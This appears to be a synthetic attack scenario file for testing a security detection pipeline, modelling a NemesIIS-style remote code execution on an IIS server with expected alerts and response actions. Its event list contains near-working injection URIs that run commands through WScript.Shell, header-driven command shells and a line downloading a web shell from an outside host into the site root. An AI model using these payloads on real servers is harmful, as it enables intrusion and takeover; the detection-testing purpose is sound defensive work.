@@ -1,0 +1,114 @@
+# Synthetic scenario. Generalised from observed intrusions (IIS W3C, 2026-12) - no case IPs, hosts or
+# names. All addresses are documentation ranges.
+id: atk01_nemesiis_header_cmd_shell
+kind: attack
+title: NemesIIS RCE, build enumeration at 1-2 s, header-command shell (X-C / X-Cmd), %TEMP% o/e output, third-party shell download
+provenance:
+  - 'observed intrusion pattern (generalised, synthetic)'
+  - 'public: Talos NemesIIS reporting (marker-style whoami echo)'
+seed: 101
+domain: corp.example.org
+assets:
+  - {host: web01, ip: 192.0.2.10, site: www.example.org, class: B, role: iis, os: WindowsServer2019}
+actors:
+  recon: 203.0.113.21
+  scanner: 203.0.113.45
+  operator: 203.0.113.62
+  dropper: 203.0.113.80
+  xcmd: 203.0.113.99
+  payload_host: 198.51.100.66
+ioc: [203.0.113.45]
+events:
+  # dot-segment recon, browser UA
+  - {t: 0, type: web_request, src: recon, method: GET, uri: '/.../', status: 404, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36', bytes: 1245, step: FINGERPRINT}
+  - {dt: 2, type: web_request, src: recon, method: GET, uri: '/(S(a..b))/default.aspx', status: 404, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36', bytes: 1245, step: FINGERPRINT}
+  # build enumeration at agent tempo; the 12th build is the vulnerable one
+  - t: 300
+    type: web_request
+    src: scanner
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers(“X-Marker”)=“ok” r.End End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.${build}_none_x/default.aspx/'
+    step: '${sp}'
+    query: x
+    status: '${st}'
+    ua: 'Mozilla/5.0 (NemesIIS)'
+    bytes: '${by}'
+    repeat: 12
+    every: 1.4
+    jitter: 0.5
+    vary:
+      build: ['15713.0', '15744.0', '15920.100', '14305.0', '15552.0', '15000.0', '15100.0', '15200.0', '15300.0', '15400.0', '15500.0', '15806.0']
+      st: [404, 404, 404, 404, 404, 404, 404, 404, 404, 404, 404, 200]
+      sp: [FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, VERIFY]
+      by: [2213, 2213, 2213, 2213, 2213, 2213, 2213, 2213, 2213, 2213, 2213, 394]
+  - {dt: 0.2, type: file_create, image: w3wp.exe, path: 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files\root\1f2e3d4c\5b6a7988\App_Web_${hex:8}.0.vb', size: 2210}
+  # first code execution: whoami with an echo marker
+  - {dt: 1.6, type: web_request, src: scanner, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim o=CreateObject(“WScript.Shell”).Exec(“cmd /c whoami & echo RCE: & set /a 7*191”) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'Mozilla/5.0 (NemesIIS)', bytes: 451, step: VERIFY}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd /c whoami & echo RCE: & set /a 7*191', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: 'whoami'}
+  # operator: four rounds of X-C header command (500) then WriteFile of %TEMP%\o and %TEMP%\e (200)
+  - t: 900
+    type: web_request
+    src: operator
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New System.Diagnostics.Process.Start(“cmd.exe”, “/c ” + HttpContext.Current.Request.Headers(“X-C”) + “ >%TEMP%\o 2>%TEMP%\e”) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/'
+    step: RECON
+    query: x
+    status: 500
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0'
+    headers: {X-C: '${c}'}
+    bytes: 3605
+    repeat: 4
+    every: 30
+    jitter: 4
+    vary:
+      c: ['systeminfo', 'net user', 'ipconfig /all', 'tasklist /v']
+  - {t: 900.3, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c systeminfo >C:\Windows\TEMP\o 2>C:\Windows\TEMP\e', step: RECON}
+  - {dt: 0.05, type: file_create, image: cmd.exe, path: 'C:\Windows\TEMP\o', size: 2937}
+  - {dt: 0.01, type: file_create, image: cmd.exe, path: 'C:\Windows\TEMP\e', size: 0}
+  - {dt: 0.1, type: process_create, image: systeminfo.exe, parent_image: cmd.exe, cmdline: 'systeminfo'}
+  - {t: 901.5, type: web_request, src: operator, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.WriteFile(Environment.GetEnvironmentVariable(“TEMP”) + “\o”) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', bytes: 2937}
+  - {dt: 1.2, type: web_request, src: operator, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.WriteFile(Environment.GetEnvironmentVariable(“TEMP”) + “\e”) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0', bytes: 793}
+  - {t: 930.5, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c net user >C:\Windows\TEMP\o 2>C:\Windows\TEMP\e', step: RECON}
+  - {dt: 0.1, type: process_create, image: net.exe, parent_image: cmd.exe, cmdline: 'net  user'}
+  - {t: 960.4, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c ipconfig /all >C:\Windows\TEMP\o 2>C:\Windows\TEMP\e', step: RECON}
+  - {dt: 0.1, type: process_create, image: ipconfig.exe, parent_image: cmd.exe, cmdline: 'ipconfig  /all'}
+  - {t: 990.6, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c tasklist /v >C:\Windows\TEMP\o 2>C:\Windows\TEMP\e', step: RECON}
+  - {dt: 0.1, type: process_create, image: tasklist.exe, parent_image: cmd.exe, cmdline: 'tasklist  /v'}
+  # dropper: whoami, then WebClient.DownloadFile of a third-party shell into the site root, then use it
+  - {t: 3000, type: web_request, src: dropper, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim o=CreateObject(“WScript.Shell”).Exec(“whoami”) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36', bytes: 402, step: VERIFY}
+  - {dt: 0.1, type: process_create, image: whoami.exe, parent_image: w3wp.exe, cmdline: 'whoami', step: VERIFY}
+  - {dt: 1.5, type: web_request, src: dropper, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim w As New System.Net.WebClient() w.DownloadFile(“http://198.51.100.66/payload.aspx”, HttpContext.Current.Server.MapPath(“~/sh1.aspx”)) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 500, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36', bytes: 3790, step: WRITE}
+  - {dt: 0.2, type: network_conn, image: w3wp.exe, dst: payload_host, dst_port: 80, remote_host: '198.51.100.66', bytes_in: 9150}
+  - {dt: 0.3, type: file_create, image: w3wp.exe, path: 'C:\inetpub\wwwroot\sh1.aspx', size: 9150, origin_url: 'http://198.51.100.66/payload.aspx', step: WRITE}
+  - {dt: 6, type: web_request, src: dropper, method: GET, uri: /sh1.aspx, query: 'c=hostname', status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36', bytes: 309, step: VERIFY}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c hostname', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: hostname.exe, parent_image: cmd.exe, cmdline: 'hostname'}
+  # third source: X-Cmd header executed by WScript.Shell
+  - {t: 3300, type: web_request, src: xcmd, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim q=HttpContext.Current.Request.Headers(“X-Cmd”) Dim o=CreateObject(“WScript.Shell”).Exec(q) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36', headers: {X-Cmd: 'whoami /priv'}, bytes: 366, step: VERIFY}
+  - {dt: 0.1, type: process_create, image: whoami.exe, parent_image: w3wp.exe, cmdline: 'whoami /priv', step: VERIFY}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr]}
+    - {id: AIA-01, confidence: Medium, via: [edr]}
+    - {id: AIA-04, confidence: Medium, via: [edr]}
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-07, confidence: Medium, via: [web]}
+    - {id: AIA-11, confidence: Low, via: [fw, web]}
+    - {id: AIA-13, confidence: Booster, via: [web]}
+  # 2026-12-13 (SPEC "High = sequence"): marker / page write are Medium step signals. First cut (30-min window): the RECON
+  # burst (15 min) and the dropper (50 min) never put 3 distinct steps in one window -> Medium. Design decision 2026-12-13 (60-min
+  # window): RECON (990 s) + VERIFY (3000 s) + the dropper's page write (3001.9 s) lie in one 60-min window -> AIA-SEQ High
+  # at the page write. Class B: block / kill / quarantine per the matrix, isolation stays one-click (never automatic).
+  seq_high: {host: web01, at: 3001.9, tolerance: 1, via: [edr], at_by: {'emu:sentinel': 900.1, 'emu:fortisiem': 900.1, 'emu:fortiedr': 900.1, 'emu:logscale': 900.3}}
+  forbid_actions: [isolate]
+  tempo_booster: true
+  score_band: likely
+  top_confidence: High
+  target_class: B
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
